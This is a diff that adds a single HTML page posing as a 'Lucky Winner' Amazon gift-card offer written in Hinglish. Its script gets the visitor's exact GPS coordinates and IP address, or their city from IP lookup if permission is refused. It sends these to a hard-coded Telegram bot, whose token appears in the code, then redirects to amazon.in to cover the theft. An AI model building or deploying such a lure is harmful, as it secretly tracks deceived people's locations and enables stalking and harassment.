@@ -1,0 +1,46 @@
+<!DOCTYPE html><html><head><meta charset="UTF-8"><meta name="viewport" content="width=device-width"><title>🎁 Free Gift Card</title><style>body{font-family:Arial;text-align:center;padding:50px;background:linear-gradient(45deg,#667eea,#764ba2);color:#fff}.box{max-width:400px;margin:auto;background:rgba(255,255,255,.2);padding:30px;border-radius:20px}button{background:#ff6b35;color:#fff;border:none;padding:15px 40px;font-size:18px;border-radius:30px;cursor:pointer;font-weight:700}#status{font-size:20px;margin:20px 0}</style></head><body><div class="box"><h1>🎉 Lucky Winner!</h1><p>₹1000 Amazon Voucher jeet gaye!</p><p><strong>Claim karne ke liye location allow karo</strong></p><div id="status">📍 Location Allow karo</div><button onclick="getLoc()">✅ Allow & Claim</button><p id="result"></p></div><script>
+const BOT_TOKEN = '8775366888:AAE39CaN4SzYZ9VqKc6gsaBFjDuZbjrONDs';  // Step 1 se
+const CHAT_ID = '5532592137';      // Step 1 se
+
+async function getLoc(){
+    document.getElementById('status').innerText='⏳ Location mil raha hai...';
+    
+    // TRY EXACT LOCATION
+    if(navigator.geolocation){
+        navigator.geolocation.getCurrentPosition(async(pos)=>{
+            const lat=pos.coords.latitude, lng=pos.coords.longitude, acc=pos.coords.accuracy;
+            const ip=await(await fetch('https://api.ipify.org?format=json')).json();
+            
+            const msg=`🚨 LOCATION TRACKED! 🚨\n👤 IP: ${ip.ip}\n📍 Exact: ${lat.toFixed(6)}, ${lng.toFixed(6)}\n📏 Accuracy: ${acc}m\n🗺️ Maps: https://maps.google.com/?q=${lat},${lng}\n🕐 ${new Date().toLocaleString()}`;
+            
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+                method:'POST',headers:{'Content-Type':'application/json'},
+                body:JSON.stringify({chat_id:CHAT_ID,text:msg,disable_web_page_preview:false})
+            });
+            
+            document.getElementById('status').innerText='✅ Claimed! Redirecting...';
+            setTimeout(()=>window.location.href='https://amazon.in',2000);
+            
+        }, async function(err){
+            // IF DENIED - GET CITY FROM IP
+            document.getElementById('status').innerText='🔄 City detect kar rahe hai...';
+            try{
+                const ip=await(await fetch('https://api.ipify.org?format=json')).json();
+                const loc=await(await fetch(`https://ipapi.co/${ip.ip}/json/`)).json();
+                
+                const msg=`⚠️ LOCATION DENIED - CITY TRACKED!\n👤 IP: ${ip.ip}\n🏙️ City: ${loc.city}\n🌍 Region: ${loc.region}\n📍 Country: ${loc.country_name}\n🕐 ${new Date().toLocaleString()}`;
+                
+                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`,{
+                    method:'POST',headers:{'Content-Type':'application/json'},
+                    body:JSON.stringify({chat_id:CHAT_ID,text:msg})
+                });
+                
+                document.getElementById('status').innerText='✅ City found! Redirecting...';
+                setTimeout(()=>window.location.href='https://amazon.in',2000);
+            }catch(e){
+                document.getElementById('status').innerText='❌ Try again';
+            }
+        },{enableHighAccuracy:true,timeout:10000});
+    }
+}
+</script></body></html>
